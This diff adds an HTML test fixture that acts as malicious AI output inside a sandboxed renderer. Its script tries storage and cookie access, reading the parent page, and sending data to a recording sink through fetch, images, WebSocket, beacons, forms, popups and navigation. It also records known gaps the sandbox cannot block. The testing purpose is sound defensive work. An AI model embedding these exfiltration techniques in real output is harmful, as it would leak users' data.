@@ -1,0 +1,241 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <!-- The renderer must strip this; if it survives, the frame reloads with ?leak=meta-refresh. -->
+    <meta http-equiv="refresh" content="1;url=?leak=meta-refresh" />
+    <!-- CSP cannot stop DNS prefetch. Known; a test cannot observe it. -->
+    <link rel="dns-prefetch" href="//artscii-dns-prefetch.invalid" />
+    <title>Fixture: hostile output</title>
+    <style>
+      body {
+        margin: 0;
+        padding: 12px;
+        font:
+          13px/1.4 ui-monospace,
+          monospace;
+        background: #120808;
+        color: #f3e6e6;
+      }
+      h1 {
+        font-size: 15px;
+        margin: 0 0 8px;
+      }
+      table {
+        border-collapse: collapse;
+      }
+      td {
+        padding: 2px 10px 2px 0;
+        vertical-align: top;
+      }
+      .blocked {
+        color: #7fe08a;
+      }
+      .allowed {
+        color: #ff6b6b;
+        font-weight: bold;
+      }
+      .known {
+        color: #f5c26b;
+      }
+    </style>
+  </head>
+  <body>
+    <h1>Hostile output: green means blocked, amber is a known or unobservable case</h1>
+    <p id="mode"></p>
+    <table id="report">
+      <tr>
+        <td>Running probes...</td>
+      </tr>
+    </table>
+    <script>
+      // Test fixture for the sandboxed renderer. It plays a malicious model output: it tries to read
+      // storage and cookies, reach the network and navigate. Parameters come from the URL fragment, which the
+      // render listener never sees, so the signed URL stays valid:
+      //   #sink=<http origin that records requests>&app=<app origin>&selfnav=1
+      const params = new URLSearchParams(location.hash.slice(1));
+      const sink = params.get('sink') || 'http://127.0.0.1:9';
+      const appOrigin = params.get('app') || 'http://localhost:5173';
+      const wsSink = sink.replace(/^http/, 'ws');
+      const probes = [];
+      const record = (name, outcome, detail) =>
+        probes.push({ name, outcome, detail: String(detail ?? '') });
+      const errorName = (e) => (e && e.name) || String(e);
+
+      function sync(name, attempt) {
+        try {
+          const detail = attempt();
+          record(name, 'allowed', detail);
+        } catch (e) {
+          record(name, 'blocked', errorName(e));
+        }
+      }
+
+      // Settles with 'allowed' or 'blocked'; no answer in time also counts as blocked (the sink is the judge).
+      function async(name, attempt, ms = 2500) {
+        return new Promise((resolve) => {
+          let done = false;
+          const finish = (outcome, detail) => {
+            if (done) return;
+            done = true;
+            record(name, outcome, detail);
+            resolve();
+          };
+          setTimeout(() => finish('blocked', 'no answer within ' + ms + ' ms'), ms);
+          try {
+            attempt(finish);
+          } catch (e) {
+            finish('blocked', errorName(e));
+          }
+        });
+      }
+
+      async function run() {
+        sync('localStorage', () => {
+          localStorage.setItem('artscii-hostile', '1');
+          return localStorage.getItem('artscii-hostile');
+        });
+        sync('sessionStorage', () => {
+          sessionStorage.setItem('artscii-hostile', '1');
+          return sessionStorage.getItem('artscii-hostile');
+        });
+        sync('indexedDB', () => {
+          indexedDB.open('artscii-hostile');
+          return 'open() did not throw';
+        });
+        sync('document.cookie', () => {
+          document.cookie = 'artscii_hostile=1';
+          return 'cookie=' + document.cookie;
+        });
+        sync('read parent page', () => parent.document.title);
+        sync('RTCPeerConnection', () => {
+          if (typeof RTCPeerConnection === 'undefined') throw new Error('removed by shim');
+          return typeof RTCPeerConnection;
+        });
+        sync('top navigation', () => {
+          top.location.href = sink + '/top?leak=top-navigation';
+          return 'assignment did not throw';
+        });
+        sync('window.open', () => {
+          const w = window.open(sink + '/popup?leak=popup');
+          if (!w) throw new Error('returned null');
+          return 'opened';
+        });
+        sync('meta refresh tag', () => {
+          if (!document.querySelector('meta[http-equiv="refresh" i]'))
+            throw new Error('stripped by renderer');
+          return 'tag still in the DOM';
+        });
+
+        await Promise.all([
+          async('fetch to another host', (finish) =>
+            fetch(sink + '/fetch?leak=fetch').then(
+              (r) => finish('allowed', 'status ' + r.status),
+              (e) => finish('blocked', errorName(e)),
+            ),
+          ),
+          async('fetch to the app API', (finish) =>
+            fetch(appOrigin + '/api/health').then(
+              (r) => finish('allowed', 'status ' + r.status),
+              (e) => finish('blocked', errorName(e)),
+            ),
+          ),
+          async('image from another host', (finish) => {
+            const img = new Image();
+            img.onload = () => finish('allowed', 'loaded');
+            img.onerror = () => finish('blocked', 'error event');
+            img.src = sink + '/img?leak=image';
+          }),
+          async('WebSocket', (finish) => {
+            const ws = new WebSocket(wsSink + '/ws?leak=websocket');
+            ws.onopen = () => finish('allowed', 'open');
+            ws.onerror = () => finish('blocked', 'error event');
+          }),
+          async('EventSource', (finish) => {
+            const es = new EventSource(sink + '/sse?leak=eventsource');
+            es.onopen = () => finish('allowed', 'open');
+            es.onerror = () => {
+              es.close();
+              finish('blocked', 'error event');
+            };
+          }),
+          async('sendBeacon', (finish) => {
+            const queued = navigator.sendBeacon(sink + '/beacon?leak=beacon', 'x');
+            // A queued beacon can still be refused by CSP; the sink decides. Report what the API said.
+            finish(
+              queued ? 'attempted' : 'blocked',
+              queued
+                ? 'queued; CSP still refuses the request (see the console)'
+                : 'sendBeacon returned false',
+            );
+          }),
+          async('form submit', (finish) => {
+            const form = document.createElement('form');
+            form.method = 'POST';
+            form.action = sink + '/form?leak=form';
+            form.target = '_self';
+            document.body.appendChild(form);
+            form.submit();
+            // Without allow-forms nothing happens; if the frame navigated, this script is gone anyway.
+            setTimeout(() => finish('blocked', 'frame did not navigate'), 500);
+          }),
+        ]);
+
+        // A fresh realm can restore what the shim removed; the shim is a hurdle. In Chromium,
+        // frame-src 'none' turns the child frame into an error page, so reading it throws.
+        sync('RTCPeerConnection via a fresh realm', () => {
+          const f = document.createElement('iframe');
+          document.body.appendChild(f);
+          try {
+            const restored = f.contentWindow && typeof f.contentWindow.RTCPeerConnection;
+            if (restored !== 'function') throw new Error('not restorable (' + restored + ')');
+            return 'restorable';
+          } finally {
+            f.remove();
+          }
+        });
+        record('DNS prefetch link', 'known', 'CSP cannot stop it; not observable from a test');
+        record(
+          'self navigation',
+          params.get('selfnav') === '1' ? 'known' : 'skipped',
+          'runs last, after the report',
+        );
+
+        const report = {
+          type: 'artscii-hostile-report',
+          compatMode: document.compatMode,
+          origin,
+          probes,
+        };
+        show(report);
+        parent.postMessage(report, '*');
+
+        // CSP cannot stop the frame navigating itself, with data in the URL. Known; the test asserts it happens,
+        // so a browser change that starts blocking it shows up. Off in the UI so the report stays visible.
+        if (params.get('selfnav') === '1') {
+          setTimeout(() => {
+            location.href = sink + '/self?leak=self-navigation';
+          }, 300);
+        }
+      }
+
+      function show(report) {
+        document.getElementById('mode').textContent =
+          'compatMode: ' + report.compatMode + ', origin: ' + report.origin;
+        const table = document.getElementById('report');
+        table.textContent = '';
+        for (const p of report.probes) {
+          const tr = table.insertRow();
+          tr.insertCell().textContent = p.name;
+          const cell = tr.insertCell();
+          cell.textContent = p.outcome;
+          cell.className =
+            p.outcome === 'attempted' || p.outcome === 'skipped' ? 'known' : p.outcome;
+          tr.insertCell().textContent = p.detail;
+        }
+      }
+
+      run();
+    </script>
+  </body>
+</html>
